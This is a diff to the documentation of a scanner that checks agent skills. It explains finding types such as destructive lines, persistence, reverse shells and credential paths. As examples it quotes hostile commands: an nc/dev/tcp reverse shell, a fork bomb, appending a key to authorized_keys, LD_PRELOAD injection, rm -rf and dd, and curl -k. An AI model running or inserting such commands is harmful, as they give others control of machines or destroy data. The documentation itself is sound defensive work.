@@ -60,11 +60,11 @@ What matches: [Text patterns](security-scan.md#text-patterns).
 
 ## binary
 
-The skill holds a file that is not plain text, or a text file with NUL bytes, which an editor can show differently from what an agent reads. The scan cannot tell what such a file does.
+The skill holds a file that is not plain text, or a text file with NUL bytes, which an editor can show differently from what an agent reads. The scan cannot tell what a binary file does.
 
-Normal for images and fonts. Check where any other binary came from.
+Normal for images and fonts. Check what any other file is, and does.
 
-Look closer when the file is a program or a library, or the skill never mentions it.
+Look closer when the file is a program or a library, a text file has NUL bytes, or the skill never mentions the file.
 
 What matches: [Files](security-scan.md#files).
 
@@ -82,7 +82,7 @@ What matches: [Text patterns](security-scan.md#text-patterns).
 
 A word mixes Latin letters with letters of another script that look the same, such as a Cyrillic `а`, or a host name is written in its encoded form (`xn--`). The detail names the letters, or shows the decoded host. In an address, one such letter leads to another site than the one you read.
 
-Normal for math symbols and names in other languages. Check the address.
+Normal for math symbols and other languages. Check the word or address.
 
 Look closer when the address looks like one that you know. Type it yourself and compare.
 
@@ -110,11 +110,11 @@ What matches: [Credential disclosure](security-scan.md#credential-disclosure).
 
 ## credential-paths
 
-The skill names a place that holds keys or passwords, such as `~/.ssh` or `~/.aws`. That can be a public key, or a mention in a sentence.
+The skill names a place that holds keys or passwords: SSH and cloud logins, package registry logins, the keychain, the password files of a browser, or the account files of the system. The line can read it, write to it, or only name it. Some of these places hold public keys.
 
-Normal in a skill for SSH or a cloud tool. Check if anything reads it.
+Normal when the skill works with that login. Check what it does with it.
 
-Look closer when a command copies, prints, or sends the file.
+Look closer when a command copies, prints, or sends the file, or the skill has nothing to do with that login.
 
 What matches: [Credentials](security-scan.md#credentials).
 
@@ -130,21 +130,53 @@ What matches: [Text patterns](security-scan.md#text-patterns).
 
 ## dependency-source
 
-A line installs from another source than the default registry, takes a package from a URL or a Git repository, or turns off the check that a server is who it says.
+A line changes where packages come from, or turns off the check that a server is the one it claims to be. There are two kinds, and `nik` shows which one it found.
 
-Normal with a private registry. Check that you trust the host.
+### Names the source that packages come from
 
-Look closer when the address starts with `http://`, or you do not know the host.
+For example, `pip install --index-url`, `npm config set registry`, a package from a URL or a Git repository, or a variable such as `PIP_INDEX_URL`. The line can install something, or only set the address for later installs.
+
+Normal for a private registry or a fork. Check if you trust the address.
+
+Look closer when the address starts with `http://`, which anyone between you and the server can change, or you do not know the host.
+
+### Skips the check of a server's certificate
+
+For example, `curl -k`, `wget --no-check-certificate`, or `pip install --trusted-host`. Someone on the network can then answer in place of the server, also when you know and trust its address.
+
+Normal with a test server of your own. Check why the check is off.
+
+Look closer when the line downloads something that runs, or sends a password or a token.
 
 What matches: [Dependency sources](security-scan.md#dependency-sources).
 
 ## destructive
 
-A line deletes files, overwrites a disk or Git history, or changes who can use a file. Many of these lines only clean up files that the skill made.
+A line deletes or overwrites data, changes who can use a file, or starts processes without end. There are three kinds, and `nik` shows which one it found.
 
-Normal in a cleanup or install step. Check which files it touches.
+### Deletes or overwrites data
 
-Look closer when the path is a variable that can be empty, your home directory, or a system directory.
+For example, `rm -rf build`, `dd` to a disk, `mkfs`, `git push --force`, `git reset --hard`, or `history -c`. Many of these lines only clean up what the skill made.
+
+Normal in a cleanup step. Check exactly what it deletes or overwrites.
+
+Look closer when the path is a variable that can be empty, your home directory, a system directory, or a disk.
+
+### Changes who can use a file, or writes it as root
+
+For example, `chmod 777`, a set-uid mode, `sudo chown`, `sudo chmod`, or `sudo tee`. The file can then be read, changed, or run by others, or it is one that only an administrator can write.
+
+Normal in an install step. Check which file, and who can use it after.
+
+Look closer when the file is in `/etc`, or everyone can write to it after.
+
+### Starts copies of itself without end
+
+For example, `:(){ :|:& };:`, a fork bomb. It touches no file. Each copy starts two more, until the machine stops responding.
+
+Normal only in text about this attack. Check that nothing runs it.
+
+Look closer when the line stands in a script, or the skill tells the agent to run it.
 
 What matches: [Text patterns](security-scan.md#text-patterns).
 
@@ -174,7 +206,7 @@ The skill names a variable that sounds like a secret, a `.env` file, or the whol
 
 Normal in a script that calls an API. Check where the value goes.
 
-Look closer when the same file sends data to a host that has nothing to do with the key.
+Look closer when the same file sends data to a host that has nothing to do with the key, or the line takes the whole environment.
 
 What matches: [Text patterns](security-scan.md#text-patterns).
 
@@ -280,9 +312,9 @@ What matches: [Files](security-scan.md#files).
 
 ## invisible-unicode
 
-The text holds characters that show nothing on screen. They can hide words from you that the agent reads. A single one is often left over from copying.
+The text holds characters that show nothing on screen. They can hide words from you that the agent reads, or change the order in which you see a line. A single one is often left over from copying, and right-to-left languages need some of them.
 
-Normal in text pasted from a web page. Check the line for hidden words.
+Normal in pasted or right-to-left text. Check the line for hidden words.
 
 Look closer when the detail shows words that you do not see in the file.
 
@@ -300,11 +332,11 @@ What matches: [Link mismatch](security-scan.md#link-mismatch).
 
 ## load-time-exec
 
-A command stands in a form that Claude Code runs as soon as it loads the skill, before the agent reads a word of it. Nobody asks you first. This holds for `SKILL.md`. In another file, the command runs only if an agent loads that file as a skill.
+A command stands in a form that Claude Code runs when it loads the skill, before the agent reads a word of it. In `SKILL.md`, the command runs without asking you when a permission allows it: the `allowed-tools` of the skill, or your own settings. A command that is not allowed can stop the skill from loading. In another file, the command runs only if an agent loads that file as a skill.
 
 Normal for facts such as the Git status. Check what the command does.
 
-Look closer when the command changes files or uses the network.
+Look closer when the command changes files or uses the network, or `allowed-tools` allows it.
 
 What matches: [Load-time execution](security-scan.md#load-time-execution).
 
@@ -330,11 +362,31 @@ What matches: [Money movement](security-scan.md#money-movement).
 
 ## persistence
 
-A line touches something that runs again later: a schedule, a service, a Git hook, or a file that your shell reads at each start. It can add an entry, or only list what is there. What it adds stays after you remove the skill.
+A line touches something that has an effect later, after the skill is done. There are three kinds, and `nik` shows which one it found.
 
-Normal in a skill that sets up a schedule. Check what is added, and when.
+### Touches something that runs again later
+
+For example, `crontab`, a `launchd` or `systemd` service, a Git hook, a Windows Run key, or a file that your shell reads at each start. The line can add an entry, or only list or remove what is there. What it adds stays after you remove the skill.
+
+Normal for setting up a schedule or a shell. Check what runs, and when.
 
 Look closer when the skill does not tell you that it does this, or how to undo it.
+
+### Adds a key that can log in over SSH
+
+For example, `cat key.pub >> ~/.ssh/authorized_keys`. Whoever has the private half of that key can log in over SSH, until the line is removed. Nothing has to run for that.
+
+Normal when you set up a server. Check whose key it adds, and where.
+
+Look closer when the key is not yours, or the skill does not say whose it is.
+
+### Loads a library into other programs
+
+For example, `LD_PRELOAD`, `DYLD_INSERT_LIBRARIES`, or `/etc/ld.so.preload`. The library runs inside other programs. With a variable, this holds for the programs that get the variable, and it ends with the shell that set it unless a file sets it again. `/etc/ld.so.preload` holds for every program until someone changes it back.
+
+Normal in debugging or profiling. Check which library, and who loads it.
+
+Look closer when the library comes with the skill or from a download, or the line writes to `/etc/ld.so.preload`.
 
 What matches: [Persistence](security-scan.md#persistence).
 
@@ -382,19 +434,31 @@ What matches: [Text patterns](security-scan.md#text-patterns).
 
 ## reverse-shell
 
-A line looks like the start of a remote shell, with which someone on another host can type commands on your machine. The scan goes by the form of the line. `pty.spawn("/bin/sh")` alone starts a shell on your machine, and a terminal tool can need that.
+A line has a form that remote shells use, or runs a PowerShell command that is encoded. The scan goes by the form of the line. There are two kinds, and `nik` shows which one it found.
 
-Normal in security training or a terminal tool. Check if it connects out.
+### Looks like a shell that another host can control
 
-Look closer when a host and a port are in the line, or a socket is opened near it. Do not install the skill then, unless it is about security testing.
+For example, `nc -e /bin/sh host 1234` or `/dev/tcp/host/1234`. Such a line can let someone on another host type commands on your machine. It can also only test whether a port is open. `pty.spawn("/bin/sh")` alone starts a shell on your machine, and a terminal tool can need that.
+
+Normal in a port check or local terminal. Check if a host gets a shell.
+
+Look closer when a shell and a host are in the same line, or a socket is opened near it. Do not install the skill then, unless it is about security testing.
+
+### Runs an encoded PowerShell command
+
+For example, `powershell -enc` and a long text. You cannot read such a command until you decode it from base64, and the scan does not decode it.
+
+Normal in some Windows tools. Check the command after you decode it.
+
+Look closer when the skill does not say what the command does.
 
 What matches: [Text patterns](security-scan.md#text-patterns).
 
 ## silent-exec
 
-A line starts a process in the background, or hides its output. It can run on after the agent is done.
+A line starts a process that can outlive the command that started it, or hides all of its output. You may not notice that it runs.
 
-Normal for a local server. Check what keeps running after the task.
+Normal for a local server. Check what runs, and whether it ever stops.
 
 Look closer when the same file downloads the program that it starts.
 
@@ -404,7 +468,7 @@ What matches: [Text patterns](security-scan.md#text-patterns).
 
 The skill sets how the agent runs it: the model, the effort, the paths it applies to, or the shell.
 
-Normal in many skills. Check that the model, effort, or paths suit you.
+Normal in many skills. Check that these settings suit you.
 
 Look closer when the paths cover more files than the skill needs.
 
